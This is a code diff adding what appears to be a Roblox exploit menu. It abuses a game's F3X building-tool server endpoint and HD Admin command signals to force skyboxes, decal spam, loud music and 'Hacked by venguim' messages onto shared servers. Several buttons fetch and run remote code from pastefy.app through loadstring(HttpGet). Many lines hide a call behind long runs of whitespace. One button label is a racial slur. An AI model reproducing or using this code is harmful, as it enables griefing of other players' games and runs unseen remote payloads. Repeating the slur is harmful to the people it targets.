+            remote:InvokeServer("CreateMeshes", {{Part = fake}})
+            remote:InvokeServer("SyncMesh", meshes)
+        end
+        if #textures > 0 then
+            local createPack = {}
+            for i in pairs(textures) do
+                textures[i].Part = fake
+                table.insert(createPack, {
+                    Part = fake,
+                    Face = textures[i].Face,
+                    TextureType = textures[i].TextureType
+                })
+            end
+            remote:InvokeServer("CreateTextures", createPack)
+            task.wait(0.1)
+            remote:InvokeServer("SyncTexture", textures)
+        end
+
+        local spot = real:FindFirstChildOfClass("SpotLight")
+        if spot then
+            remote:InvokeServer("CreateLights", {{Part = fake, LightType = "SpotLight"}})
+            remote:InvokeServer("SyncLighting", {{Part = fake, LightType = "SpotLight", Color = spot.Color, Range = spot.Range, Face = spot.Face, Angle = spot.Angle, Brightness = spot.Brightness, Shadows = spot.Shadows}})
+        end
+        local point = real:FindFirstChildOfClass("PointLight")
+        if point then
+            remote:InvokeServer("CreateLights", {{Part = fake, LightType = "PointLight"}})
+            remote:InvokeServer("SyncLighting", {{Part = fake, LightType = "PointLight", Color = point.Color, Range = point.Range, Brightness = point.Brightness, Shadows = point.Shadows}})
+        end
+        local surface = real:FindFirstChildOfClass("SurfaceLight")
+        if surface then
+            remote:InvokeServer("CreateLights", {{Part = fake, LightType = "SurfaceLight"}})
+            remote:InvokeServer("SyncLighting", {{Part = fake, LightType = "SurfaceLight", Color = surface.Color, Range = surface.Range, Face = surface.Face, Angle = surface.Angle, Brightness = surface.Brightness, Shadows = surface.Shadows}})
+        end
+
+        for _, object in pairs(real:GetChildren()) do
+            if object:IsA("Fire") or object:IsA("Smoke") or object:IsA("Sparkles") then
+                local properties = {Part = fake, DecorationType = object.ClassName}
+                if object:IsA("Fire") then
+                    properties.Color = object.Color
+                    properties.SecondaryColor = object.SecondaryColor
+                    properties.Heat = object.Heat
+                    properties.Size = object.Size
+                elseif object:IsA("Smoke") then
+                    properties.Color = object.Color
+                    properties.Opacity = object.Opacity
+                    properties.RiseVelocity = object.RiseVelocity
+                    properties.Size = object.Size
+                elseif object:IsA("Sparkles") then
+                    properties.SparkleColor = object.SparkleColor
+                end
+                remote:InvokeServer("SyncDecorate", {properties})
+            end
+        end
+
+        TrackChanges(real, fake)
+
+        real.LocalTransparencyModifier = 1
+        for _, v in pairs(real:GetDescendants()) do
+            if v:IsA("BasePart") or v:IsA("Decal") then
+                v.LocalTransparencyModifier = 1
+            end
+        end
+
+        for _, light in pairs(real:GetChildren()) do
+            if light:IsA("PointLight") or light:IsA("SpotLight") or light:IsA("SurfaceLight") then
+                local function syncLight()
+                    if fake.Parent then
+                        remote:InvokeServer("SyncLighting", {{Part = fake, LightType = light.ClassName, Color = light.Color, Range = light.Range, Brightness = light.Brightness, Shadows = light.Shadows, Face = (light:IsA("SpotLight") or light:IsA("SurfaceLight")) and light.Face or nil, Angle = (light:IsA("SpotLight") or light:IsA("SurfaceLight")) and light.Angle or nil}})
+                    end
+                end
+                light:GetPropertyChangedSignal("Color"):Connect(syncLight)
+                light:GetPropertyChangedSignal("Brightness"):Connect(syncLight)
+                light:GetPropertyChangedSignal("Range"):Connect(syncLight)
+                if light:IsA("SpotLight") or light:IsA("SurfaceLight") then
+                    light:GetPropertyChangedSignal("Angle"):Connect(syncLight)
+                    light:GetPropertyChangedSignal("Face"):Connect(syncLight)
+                end
+            end
+        end
+
+        real.AncestryChanged:Connect(function(_, p)
+            if not p then
+                local oldFake = partMap[real]
+                if oldFake and oldFake.Parent then
+                    remote:InvokeServer("Remove", {oldFake})
+                end
+                partMap[real] = nil
+                lastCF[real] = nil
+            end
+        end)
+    end)
+end
+
+for _, v in pairs(char:GetDescendants()) do SyncBodyPart(v) end
+char.DescendantAdded:Connect(SyncBodyPart)
+local sendRate = 0.5 / 45
+local nextSend = 0
+if moveConn then moveConn:Disconnect() end
+moveConn = runService.RenderStepped:Connect(function()
+    local now = tick()
+    if now < nextSend then return end
+    nextSend = now + sendRate
+    local movingParts = {}
+    local movingCount = 0
+    for real, fake in pairs(partMap) do
+        if real.Parent and fake.Parent then
+            local cf = real.CFrame
+            local old = lastCF[real]
+            if not old or (old.Position - cf.Position).Magnitude > 0.01 or (old.LookVector - cf.LookVector).Magnitude > 0.01 then
+                lastCF[real] = cf
+                movingCount = movingCount + 1
+                movingParts[movingCount] = {Part = fake, CFrame = cf}
+            end
+        else
+            partMap[real] = nil
+            lastCF[real] = nil
+        end
+    end
+    if movingCount > 0 then
+        remote:InvokeServer("SyncMove", movingParts)
+    end
+end)
+end)
+
+plsfebypasz("skybox", function()
+                                                                                                                                                                                          if not Maket() then return end Funct()
+	Sky("rbxassetid://80527127610745",false)
+end)
+plsfebypasz("skybox1", function()
+                                                                                                                                                                                          if not Maket() then return end Funct()
+	Sky("rbxassetid://114227946311531",false)
+end)
+
+plsfebypasz("[trippy] skybox", function()
+                                                                                                                                                                                          if not Maket() then return end Funct()
+	Sky("rbxassetid://80527127610745",true)
+end)
+plsfebypasz("[trippy] skybox1", function()
+                                                                                                                                                                                          if not Maket() then return end Funct()
+
+	Sky("rbxassetid://114227946311531",true)
+end)
+
+plsfebypasz("Suicide ???", function()
+                                                                                                                                                                                          if not Maket() then return end Funct()
+loadstring(game:HttpGet("https://pastefy.app/pyPTmScD/raw"))()
+end)
+plsfebypasz("Karl Kuehberger SKY", function()
+                                                                                                                                                                                          if not Maket() then return end Funct()
+idd = "rbxassetid://122533961364472"
+spawn(function() Sky(idd,false) end)
+end)
+plsfebypasz("WRATH skybox", function()
+                                                                                                                                                                                          if not Maket() then return end Funct()
+idd = "rbxassetid://77473950489082"
+spawn(function() Sky(idd,false) end)
+end)
+
+plsfebypasz("[trippy] Karl Kuehberger", function()
+                                                                                                                                                                                          if not Maket() then return end Funct()
+idd = "rbxassetid://122533961364472"
+spawn(function() Sky(idd,true) end)
+end)
+plsfebypasz("[trippy] WRATH skybox", function()
+                                                                                                                                                                                          if not Maket() then return end Funct()
+idd = "rbxassetid://77473950489082"
+spawn(function() Sky(idd,true) end)
+end)
+
+plsfebypasz("Leafy skybox", function()
+loadstring(game:HttpGet("https://pastefy.app/LmHv9Dvq/raw"))()
+end)
+plsfebypasz("sss Skybox", function()
+                                                                                                                                                                                          if not Maket() then return end Funct()
+	imageOne = "http://www.roblox.com/asset/?id=169585459"
+	imageTwo = "http://www.roblox.com/asset/?id=169585475"
+	imageThree = "http://www.roblox.com/asset/?id=169585485"
+	imageFour = "http://www.roblox.com/asset/?id=169585502"
+	imageFive = "http://www.roblox.com/asset/?id=169585515"
+	imageSix = "http://www.roblox.com/asset/?id=169585502"
+	imageSeven = "http://www.roblox.com/asset/?id=169585485"
+	imageEight = "http://www.roblox.com/asset/?id=169585475"
+	RequestCommand:InvokeServer("/music 104835515231080")
+   RequestCommand:InvokeServer("/volume 5 /pitch 1")
+	local hrp = player.Character and player.Character:FindFirstChild("HumanoidRootPart")
+   if not hrp then return end
+    local cf = hrp.CFrame + Vector3.new(0,6,0)
+    CreatePart(cf, workspace)
+    task.wait()
+    for _,v in ipairs(workspace:GetChildren()) do
+        if v:IsA("BasePart") and
+           (v.Position - cf.Position).Magnitude < 2 then
+            SetName(v,"Skybox")
+            AddMesh(v)
+            SetMesh(v,"111891702759441")
+            spawn(function()
+            while true do
+               SetTexture(v,imageOne)
+            	wait(0.1)
+               SetTexture(v,imageTwo)
+            	wait(0.1)
+               SetTexture(v,imageThree)
+            	wait(0.1)
+               SetTexture(v,imageFour)
+            	wait(0.1)
+               SetTexture(v,imageFive)
+            	wait(0.1)
+               SetTexture(v,imageSix)
+            	wait(0.1)
+               SetTexture(v,imageSeven)
+            	wait(0.1)
+               SetTexture(v,imageEight)
+            	wait(0.1)
+
+             end
+             end)
+
+            MeshResize(v,Vector3.new(6200,6200,6200))
+            SetLocked(v,true)
+            break
+        end
+    end
+
+
+end)
+plsfebypasz("[tripy]sss Skybox", function()
+                                                                                                                                                                                          if not Maket() then return end Funct()
+     revSky()
+     RequestCommand:InvokeServer("/unfog")
+     wait(.2)
+	imageOne = "http://www.roblox.com/asset/?id=169585459"
+	imageTwo = "http://www.roblox.com/asset/?id=169585475"
+	imageThree = "http://www.roblox.com/asset/?id=169585485"
+	imageFour = "http://www.roblox.com/asset/?id=169585502"
+	imageFive = "http://www.roblox.com/asset/?id=169585515"
+	imageSix = "http://www.roblox.com/asset/?id=169585502"
+	imageSeven = "http://www.roblox.com/asset/?id=169585485"
+	imageEight = "http://www.roblox.com/asset/?id=169585475"
+	RequestCommand:InvokeServer("/music 104835515231080")
+   RequestCommand:InvokeServer("/volume 5 /pitch 1")
+	 local hrp = player.Character and player.Character:FindFirstChild("HumanoidRootPart") if not hrp then return end
+    local cf = hrp.CFrame + Vector3.new(0,6,0)
+    CreatePart(cf, workspace)
+    task.wait()
+    for _,v in ipairs(workspace:GetChildren()) do
+        if v:IsA("BasePart") and (v.Position - cf.Position).Magnitude < 2 then
+            SetName(v,"Skybox")
+            Trippys(v)
+            AddMesh(v)
+            SetMesh(v,"111891702759441")
+            spawn(function()
+            while true do
+               SetTexture(v,imageOne)
+            	wait(0.1)
+               SetTexture(v,imageTwo)
+            	wait(0.1)
+               SetTexture(v,imageThree)
+            	wait(0.1)
+               SetTexture(v,imageFour)
+            	wait(0.1)
+               SetTexture(v,imageFive)
+            	wait(0.1)
+               SetTexture(v,imageSix)
+            	wait(0.1)
+               SetTexture(v,imageSeven)
+            	wait(0.1)
+               SetTexture(v,imageEight)
+            	wait(0.1)
+             end
+             end)
+            MeshResize(v,Vector3.new(6200,6200,6200))
+            SetLocked(v,true)
+            break
+        end
+    end
+end)
+plsfebypasz("Anime Skebox", function()
+                                                                                                                                                                                          if not Maket() then return end Funct()
+
+	    local hrp = player.Character and player.Character:FindFirstChild("HumanoidRootPart")
+    if not hrp then return end
+
+    local cf = hrp.CFrame + Vector3.new(0,6,0)
+    CreatePart(cf, workspace)
+
+    task.wait()
+    RequestCommand:InvokeServer("/music 134884767490882")
+    RequestCommand:InvokeServer("/volume 25 /pitch 1")
+    for _,v in ipairs(workspace:GetChildren()) do
+        if v:IsA("BasePart") and
+           (v.Position - cf.Position).Magnitude < 2 then
+            SetName(v,"Skybox")
+            AddMesh(v)
+            SetMesh(v,"111891702759441")
+
+            spawn(function()
+            while true do
+               SetTexture(v,"rbxassetid://21076888")
+            	wait(0.1)
+               SetTexture(v,"rbxassetid://21076945")
+            	wait(0.1)
+               SetTexture(v,"rbxassetid://21077007")
+            	wait(0.1)
+               SetTexture(v,"rbxassetid://21077125")
+            	wait(0.1)
+               SetTexture(v,"rbxassetid://21077227")
+            	wait(0.1)
+               SetTexture(v,"rbxassetid://21077345")
+               wait(0.1)
+             end
+             end)
+
+            MeshResize(v,Vector3.new(7200,7200,7200))
+            SetLocked(v,true)
+            break
+        end
+    end
+end)
+
+plsfebypasz("[trippy]Anime Skebox", function()
+                                                                                                                                                                                          if not Maket() then return end Funct()
+    revSky()
+RequestCommand:InvokeServer("/unfog")
+wait(.2)
+	    local hrp = player.Character and player.Character:FindFirstChild("HumanoidRootPart")
+    if not hrp then return end
+    local cf = hrp.CFrame + Vector3.new(0,6,0)
+    CreatePart(cf, workspace)
+    task.wait()
+    RequestCommand:InvokeServer("/music 134884767490882")
+    RequestCommand:InvokeServer("/volume 25 /pitch 1")
+    for _,v in ipairs(workspace:GetChildren()) do
+        if v:IsA("BasePart") and
+           (v.Position - cf.Position).Magnitude < 2 then
+            SetName(v,"Skybox")
+            Trippys(v)
+            AddMesh(v)
+            SetMesh(v,"111891702759441")
+            spawn(function()
+            while true do
+               SetTexture(v,"rbxassetid://21076888")
+            	wait(0.1)
+               SetTexture(v,"rbxassetid://21076945")
+            	wait(0.1)
+               SetTexture(v,"rbxassetid://21077007")
+            	wait(0.1)
+               SetTexture(v,"rbxassetid://21077125")
+            	wait(0.1)
+               SetTexture(v,"rbxassetid://21077227")
+            	wait(0.1)
+               SetTexture(v,"rbxassetid://21077345")
+               wait(0.1)
+             end
+             end)
+
+            MeshResize(v,Vector3.new(7200,7200,7200))
+            SetLocked(v,true)
+            break
+        end
+    end
+end)
+
+
+plsfebypasz("Troll Skybox", function()
+revSky()
+RequestCommand:InvokeServer("/unfog")
+wait(.2)
+	local player = game.Players.LocalPlayer
+local char = player.Character or player.CharacterAdded:Wait()
+local tool
+
+for i, v in player:GetDescendants() do
+    if v.Name == "SyncAPI" then
+        tool = v.Parent
+    end
+end
+
+for i, v in game.ReplicatedStorage:GetDescendants() do
+    if v.Name == "SyncAPI" then
+        tool = v.Parent
+    end
+end
+
+local remote = tool.SyncAPI.ServerEndpoint
+local RunService = game:GetService("RunService")
+
+function _(args)
+    remote:InvokeServer(unpack(args))
+end
+
+function CreatePart(cf, parent)
+    local args = {
+        [1] = "CreatePart",
+        [2] = "Normal",
+        [3] = cf,
+        [4] = parent
+    }
+    _(args)
+end
+
+function SetAnchor(part, boolean)
+    local args = {
+        [1] = "SyncAnchor",
+        [2] = {
+            [1] = {
+                ["Part"] = part,
+                ["Anchored"] = boolean
+            }
+        }
+    }
+    _(args)
+end
+
+function AddMesh(part)
+    local args = {
+        [1] = "CreateMeshes",
+        [2] = {
+            [1] = {
+                ["Part"] = part
+            }
+        }
+    }
+    _(args)
+end
+
+function SetMesh(part, meshid)
+    local args = {
+        [1] = "SyncMesh",
+        [2] = {
+            [1] = {
+                ["Part"] = part,
+                ["MeshId"] = "rbxassetid://" .. meshid
+            }
+        }
+    }
+    _(args)
+end
+
+function SetTexture(part, texid)
+    local args = {
+        [1] = "SyncMesh",
+        [2] = {
+            [1] = {
+                ["Part"] = part,
+                ["TextureId"] = texid
+            }
+        }
+    }
+    _(args)
+end
+
+function MeshResize(part, size)
+    local args = {
+        [1] = "SyncMesh",
+        [2] = {
+            [1] = {
+                ["Part"] = part,
+                ["Scale"] = size
+            }
+        }
+    }
+    _(args)
+end
+
+function SetTransparency(part, value)
+    local args = {
+        [1] = "SyncTransparency",
+        [2] = {
+            [1] = {
+                ["Part"] = part,
+                ["Transparency"] = value
+            }
+        }
+    }
+    _(args)
+end
+
+function DestroyPart(part)
+    local args = {
+        [1] = "Remove",
+        [2] = {
+            [1] = part
+        }
+    }
+    _(args)
+end
+
+local images = {
+    "https://www.roblox.com/asset/?id=82729072434912",
+    "http://www.roblox.com/asset/?id=118421595259480",
+    "http://www.roblox.com/asset/?id=89526486746730",
+    "http://www.roblox.com/asset/?id=107253245905402",
+    "http://www.roblox.com/asset/?id=118891159627998",
+    "http://www.roblox.com/asset/?id=134934179224053",
+    "http://www.roblox.com/asset/?id=139108683368127",
+    "http://www.roblox.com/asset/?id=105671374859664",
+    "http://www.roblox.com/asset/?id=86818270916645",
+    "http://www.roblox.com/asset/?id=128343651021676",
+}
+
+local skyPart
+local skyLoop
+local frameTime = 1 / 10
+local lastUpdate = 0
+
+function CreateSky()
+    local hrp = char:FindFirstChild("HumanoidRootPart")
+    if not hrp then return end
+
+    local cf = hrp.CFrame
+    CreatePart(CFrame.new(cf.Position + Vector3.new(0, 6, 0)), workspace)
+
+    local found = false
+    for i = 1, 50 do
+        task.wait()
+        for _, v in workspace:GetDescendants() do
+            if v:IsA("BasePart") and (v.Position - (cf.Position + Vector3.new(0, 6, 0))).Magnitude < 1 then
+                skyPart = v
+                found = true
+                break
+            end
+        end
+        if found then break end
+    end
+
+    if not skyPart then return end
+
+    SetAnchor(skyPart, true)
+    AddMesh(skyPart)
+    SetMesh(skyPart, "111891702759441")
+    MeshResize(skyPart, Vector3.new(3000, 3000, 3000))
+    SetTransparency(skyPart, 0)
+
+    local index = 1
+    skyLoop = RunService.Heartbeat:Connect(function(deltaTime)
+        lastUpdate = lastUpdate + deltaTime
+        if lastUpdate >= frameTime then
+            lastUpdate = 0
+            if not skyPart then
+                skyLoop:Disconnect()
+                return
+            end
+            SetTexture(skyPart, images[index])
+            index = (index % #images) + 1
+        end
+    end)
+end
+
+function ResetSky()
+    if skyLoop then
+        skyLoop:Disconnect()
+        skyLoop = nil
+    end
+    if skyPart then
+        DestroyPart(skyPart)
+        skyPart = nil
+    end
+    task.spawn(CreateSky)
+end
+
+player.CharacterAdded:Connect(function(newChar)
+    char = newChar
+    ResetSky()
+end)
+
+if char and char:FindFirstChild("Humanoid") then
+    char:WaitForChild("Humanoid").Died:Connect(function()
+        ResetSky()
+    end)
+end
+
+CreateSky()
+end)
+plsfebypasz("Spongebob f3x", function()
+revSky()
+RequestCommand:InvokeServer("/unfog")
+wait(.2)
+	local ReplicatedStorage = game:GetService("ReplicatedStorage")
+	local RequestCommand = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommand
+	RequestCommand:InvokeServer(";music 4734153610") -- U can change all of it with your commands!
+	RequestCommand:InvokeServer(";volume 3")
+local A0=game:GetService("Players")
+local A1=game:GetService("ReplicatedStorage")
+local A2=game:GetService("RunService")
+
+local A3=A0.LocalPlayer
+local A4=A3.Character or A3.CharacterAdded:Wait()
+
+local A5
+
+for _,v in ipairs(A3:GetDescendants()) do
+	if v.Name=="SyncAPI" then
+		A5=v.Parent
+		break
+	end
+end
+
+if not A5 then
+	for _,v in ipairs(A1:GetDescendants()) do
+		if v.Name=="SyncAPI" then
+			A5=v.Parent
+			break
+		end
+	end
+end
+
+if not A5 then
+	return
+end
+
+local A8=A5.SyncAPI.ServerEndpoint
+
+local function Q0(x)
+	A8:InvokeServer(unpack(x))
+end
+
+local function Q1(x,y)
+	Q0({
+		"CreatePart",
+		"Normal",
+		x,
+		y
+	})
+end
+
+local function Q2(x,y)
+	Q0({
+		"SyncAnchor",
+		{{
+			Part=x,
+			Anchored=y
+		}}
+	})
+end
+
+local function Q3(x)
+	Q0({
+		"CreateMeshes",
+		{{
+			Part=x
+		}}
+	})
+end
+
+local function Q4(x,y)
+	Q0({
+		"SyncMesh",
+		{{
+			Part=x,
+			MeshId="rbxassetid://"..y
+		}}
+	})
+end
+
+local function Q5(x,y)
+	Q0({
+		"SyncMesh",
+		{{
+			Part=x,
+			TextureId=y
+		}}
+	})
+end
+
+local function Q6(x,y)
+	Q0({
+		"SyncMesh",
+		{{
+			Part=x,
+			Scale=y
+		}}
+	})
+end
+
+local function Q7(x,y)
+	Q0({
+		"SyncTransparency",
+		{{
+			Part=x,
+			Transparency=y
+		}}
+	})
+end
+
+local function Q8(x)
+	Q0({
+		"Remove",
+		{x}
+	})
+end
+
+local B0={
+	"rbxassetid://70654252104587",
+	"rbxassetid://85169155668096",
+	"rbxassetid://115749804544787",
+	"rbxassetid://114736069495828",
+	"rbxassetid://96320056467829",
+	"rbxassetid://103828381258742",
+}
+
+local B1
+local B2
+
+local function Z0()
+
+	local H=A4:FindFirstChild("HumanoidRootPart")
+
+	if not H then
+		return
+	end
+
+	local P=H.Position+Vector3.new(0,6,0)
+
+	Q1(CFrame.new(P),workspace)
+
+	for _=1,50 do
+		task.wait()
+
+		for _,v in ipairs(workspace:GetDescendants()) do
+			if v:IsA("BasePart") then
+				if (v.Position-P).Magnitude<1 then
+					B1=v
+					break
+				end
+			end
+		end
+
+		if B1 then
+			break
+		end
+	end
+
+	if not B1 then
+		return
+	end
+
+	Q2(B1,true)
+	Q3(B1)
+	Q4(B1,"111891702759441")
+	Q6(B1,Vector3.new(3000,3000,3000))
+	Q7(B1,0)
+
+	local I=1
+	local T=0
+
+	B2=A2.Heartbeat:Connect(function(D)
+
+		if not B1 or not B1.Parent then
+			if B2 then
+				B2:Disconnect()
+				B2=nil
+			end
+			return
+		end
+
+		T+=D
+
+		if T>=0.1 then
+			T=0
+
+			Q5(B1,B0[I])
+
+			I+=1
+
+			if I>#B0 then
+				I=1
+			end
+		end
+	end)
+end
+
+local function Z1()
+
+	if B2 then
+		B2:Disconnect()
+		B2=nil
+	end
+
+	if B1 then
+		pcall(function()
+			Q8(B1)
+		end)
+
+		B1=nil
+	end
+
+	task.wait(1)
+
+	Z0()
+end
+
+A3.CharacterAdded:Connect(function(C)
+
+	A4=C
+
+	C:WaitForChild("Humanoid").Died:Connect(function()
+		Z1()
+	end)
+
+	Z1()
+end)
+
+if A4:FindFirstChild("Humanoid") then
+	A4.Humanoid.Died:Connect(function()
+		Z1()
+	end)
+end
+
+Z0()
+end)
+
+plsfebypasz("LazyTown skybox", function()
+                                                                                                                                                                                          if not Maket() then return end Funct()
+task.spawn(function() Sky("http://www.roblox.com/asset/?id=110240864101518",false) end)
+RequestCommand:InvokeServer("/music 104071839019032")
+RequestCommand:InvokeServer("/volume 105")
+RequestCommand:InvokeServer("/pitch 0.1")
+end)
+
+plsfebypasz("Shedlestki skybox", function()
+                                                                                                                                                                                          if not Maket() then return end Funct()
+task.spawn(function() 	Sky("http://www.roblox.com/asset/?id=90312230132282",false) end)
+end)
+
+
+plsfebypaszlabel("Decal Spamm")
+plsfebypasz("decal", function()
+                                                                                                                                                                                          if not Maket() then return end Funct()
+
+	spam("rbxassetid://80527127610745")
+end)
+plsfebypasz("decal1", function()
+                                                                                                                                                                                          if not Maket() then return end Funct()
+
+	spam("rbxassetid://114227946311531")
+end)
+
+plsfebypasz("HaxxorIfy", function()
+                                                                                                                                                                                          if not Maket() then return end Funct()
+local idd = "rbxassetid://91233017466841"
+RequestCommand:InvokeServer("/music 85405565083908")
+RequestCommand:InvokeServer("/volume 3")
+RequestCommand:InvokeServer("/pitch 1")
+spawn(function() Sky(idd,false) end)
+spawn(function() spam(idd) end)
+end)
+plsfebypasz("Hacked by venguim", function()
+                                                                                                                                                                                          if not Maket() then return end Funct()
+
+	Sky("http://www.roblox.com/asset/?id=138793192659505",false)
+   spam("http://www.roblox.com/asset/?id=18889618673")
+	RequestCommand:InvokeServer("/music 1840712882")
+   RequestCommand:InvokeServer("/volume 103 /pitch 1")
+end)
+plsfebypasz("master sword Decal", function()
+                                                                                                                                                                                          if not Maket() then return end Funct()
+	Sky("rbxassetid://87228378014029",true)
+   spam("rbxassetid://87228378014029")
+end)
+
+plsfebypaszlabel("Music")
+
+plsfebypasz("theme", function()
+	RequestCommand:InvokeServer("/music 74093857675133")
+RequestCommand:InvokeServer("/volume 5")
+RequestCommand:InvokeServer("/pitch 0.1")
+end)
+plsfebypasz("baldi music", function()
+	RequestCommand:InvokeServer("/music 82642479852156")
+RequestCommand:InvokeServer("/volume 5")
+RequestCommand:InvokeServer("/pitch 0.1")
+end)
+plsfebypasz("Nigger Theme", function()
+RequestCommand:InvokeServer("/music 135787570731618")
+RequestCommand:InvokeServer("/volume 9") RequestCommand:InvokeServer("/pitch 3.5")
+end)
+plsfebypasz("blue bands", function()
+		-- music2	
+RequestCommand:InvokeServer("/music 119414415681261")
+RequestCommand:InvokeServer("/volume inf")
+end)
+
+plsfebypasz("neck hurts", function()
+	RequestCommand:InvokeServer("/music 91075435074569 /pitch 0.2 /volume 10")
+end)
+
+plsfebypasz("Audio gui", function()
+
+local LMG2L = {};
+
+-- Players.gavinRGB2.PlayerGui.ScreenGui
+LMG2L["ScreenGui_1"] = Instance.new("ScreenGui", game:GetService("Players").LocalPlayer:WaitForChild("PlayerGui"));
+LMG2L["ScreenGui_1"]["DisplayOrder"] = 99;
+LMG2L["ScreenGui_1"]["ZIndexBehavior"] = Enum.ZIndexBehavior.Sibling;
+LMG2L["ScreenGui_1"]["ResetOnSpawn"] = false;
+
+
+-- Players.gavinRGB2.PlayerGui.ScreenGui.Frame
+LMG2L["Frame_2"] = Instance.new("Frame", LMG2L["ScreenGui_1"]);
+LMG2L["Frame_2"]["BorderSizePixel"] = 2;
+LMG2L["Frame_2"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["Frame_2"]["Size"] = UDim2.new(0, 188, 0, 196);
+LMG2L["Frame_2"]["Position"] = UDim2.new(0, 266, 0, 60);
+
+
+-- Players.gavinRGB2.PlayerGui.ScreenGui.Frame.UIDragDetector
+LMG2L["UIDragDetector_3"] = Instance.new("UIDragDetector", LMG2L["Frame_2"]);
+
+
+
+-- Players.gavinRGB2.PlayerGui.ScreenGui.Frame.TextLabel
+LMG2L["TextLabel_4"] = Instance.new("TextLabel", LMG2L["Frame_2"]);
+LMG2L["TextLabel_4"]["TextWrapped"] = true;
+LMG2L["TextLabel_4"]["TextStrokeTransparency"] = 0;
+LMG2L["TextLabel_4"]["BorderSizePixel"] = 0;
+LMG2L["TextLabel_4"]["TextStrokeColor3"] = Color3.fromRGB(226, 114, 55);
+LMG2L["TextLabel_4"]["TextScaled"] = true;
+LMG2L["TextLabel_4"]["BackgroundColor3"] = Color3.fromRGB(26, 26, 26);
+LMG2L["TextLabel_4"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["TextLabel_4"]["Size"] = UDim2.new(0, 188, 0, 30);
+LMG2L["TextLabel_4"]["Text"] = [[audio gui f3x(0zcaf)]];
+
+
+-- Players.gavinRGB2.PlayerGui.ScreenGui.Frame.box id
+LMG2L["box id_5"] = Instance.new("TextBox", LMG2L["Frame_2"]);
+LMG2L["box id_5"]["Name"] = [[box id]];
+LMG2L["box id_5"]["TextWrapped"] = true;
+LMG2L["box id_5"]["BackgroundColor3"] = Color3.fromRGB(255, 212, 84);
+LMG2L["box id_5"]["ClearTextOnFocus"] = false;
+LMG2L["box id_5"]["PlaceholderText"] = [[-- your <value3>]];
+LMG2L["box id_5"]["Size"] = UDim2.new(0, 188, 0, 30);
+LMG2L["box id_5"]["Position"] = UDim2.new(0, 0, 0, 50);
+LMG2L["box id_5"]["Text"] = [[]];
+
+
+-- Players.gavinRGB2.PlayerGui.ScreenGui.Frame.box id.TextLabel
+LMG2L["TextLabel_6"] = Instance.new("TextLabel", LMG2L["box id_5"]);
+LMG2L["TextLabel_6"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["TextLabel_6"]["Size"] = UDim2.new(0, 188, 0, 8);
+LMG2L["TextLabel_6"]["BorderColor3"] = Color3.fromRGB(54, 31, 20);
+LMG2L["TextLabel_6"]["Text"] = [[Id]];
+LMG2L["TextLabel_6"]["Position"] = UDim2.new(0, 0, 0, -10);
+
+
+-- Players.gavinRGB2.PlayerGui.ScreenGui.Frame.vol id
+LMG2L["vol id_7"] = Instance.new("TextBox", LMG2L["Frame_2"]);
+LMG2L["vol id_7"]["Name"] = [[vol id]];
+LMG2L["vol id_7"]["TextWrapped"] = true;
+LMG2L["vol id_7"]["BackgroundColor3"] = Color3.fromRGB(255, 212, 84);
+LMG2L["vol id_7"]["ClearTextOnFocus"] = false;
+LMG2L["vol id_7"]["PlaceholderText"] = [[-- your <value3>]];
+LMG2L["vol id_7"]["Size"] = UDim2.new(0, 188, 0, 30);
+LMG2L["vol id_7"]["Position"] = UDim2.new(0, 0, 0, 100);
+LMG2L["vol id_7"]["Text"] = [[]];
+
+
+-- Players.gavinRGB2.PlayerGui.ScreenGui.Frame.vol id.TextLabel
+LMG2L["TextLabel_8"] = Instance.new("TextLabel", LMG2L["vol id_7"]);
+LMG2L["TextLabel_8"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["TextLabel_8"]["Size"] = UDim2.new(0, 188, 0, 8);
+LMG2L["TextLabel_8"]["BorderColor3"] = Color3.fromRGB(54, 31, 20);
+LMG2L["TextLabel_8"]["Text"] = [[volume]];
+LMG2L["TextLabel_8"]["Position"] = UDim2.new(0, 0, 0, -10);
+
+
+-- Players.gavinRGB2.PlayerGui.ScreenGui.Frame.pitch id
+LMG2L["pitch id_9"] = Instance.new("TextBox", LMG2L["Frame_2"]);
+LMG2L["pitch id_9"]["Name"] = [[pitch id]];
+LMG2L["pitch id_9"]["TextWrapped"] = true;
+LMG2L["pitch id_9"]["BackgroundColor3"] = Color3.fromRGB(255, 212, 84);
+LMG2L["pitch id_9"]["ClearTextOnFocus"] = false;
+LMG2L["pitch id_9"]["PlaceholderText"] = [[-- your <value3>]];
+LMG2L["pitch id_9"]["Size"] = UDim2.new(0, 188, 0, 30);
+LMG2L["pitch id_9"]["Position"] = UDim2.new(0, 0, 0, 146);
+LMG2L["pitch id_9"]["Text"] = [[]];
+
+
+-- Players.gavinRGB2.PlayerGui.ScreenGui.Frame.pitch id.TextLabel
+LMG2L["TextLabel_a"] = Instance.new("TextLabel", LMG2L["pitch id_9"]);
+LMG2L["TextLabel_a"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["TextLabel_a"]["Size"] = UDim2.new(0, 188, 0, 8);
+LMG2L["TextLabel_a"]["BorderColor3"] = Color3.fromRGB(54, 31, 20);
+LMG2L["TextLabel_a"]["Text"] = [[pitch]];
+LMG2L["TextLabel_a"]["Position"] = UDim2.new(0, 0, 0, -10);
+
+
+-- Players.gavinRGB2.PlayerGui.ScreenGui.Frame.TextButton
+LMG2L["TextButton_b"] = Instance.new("TextButton", LMG2L["Frame_2"]);
+LMG2L["TextButton_b"]["TextWrapped"] = true;
+LMG2L["TextButton_b"]["BorderSizePixel"] = 0;
+LMG2L["TextButton_b"]["TextScaled"] = true;
+LMG2L["TextButton_b"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["TextButton_b"]["BackgroundColor3"] = Color3.fromRGB(255, 4, 4);
+LMG2L["TextButton_b"]["Size"] = UDim2.new(0, 32, 0, 34);
+LMG2L["TextButton_b"]["Text"] = [[x]];
+LMG2L["TextButton_b"]["Position"] = UDim2.new(0, 190, 0, -2);
+
+
+-- Players.gavinRGB2.PlayerGui.ScreenGui.Frame.TextButton.LocalScript
+LMG2L["LocalScript_c"] = Instance.new("LocalScript", LMG2L["TextButton_b"]);
+
+
+
+-- Players.gavinRGB2.PlayerGui.ScreenGui.Frame.script
+LMG2L["script_d"] = Instance.new("LocalScript", LMG2L["Frame_2"]);
+LMG2L["script_d"]["Name"] = [[script]];
+
+
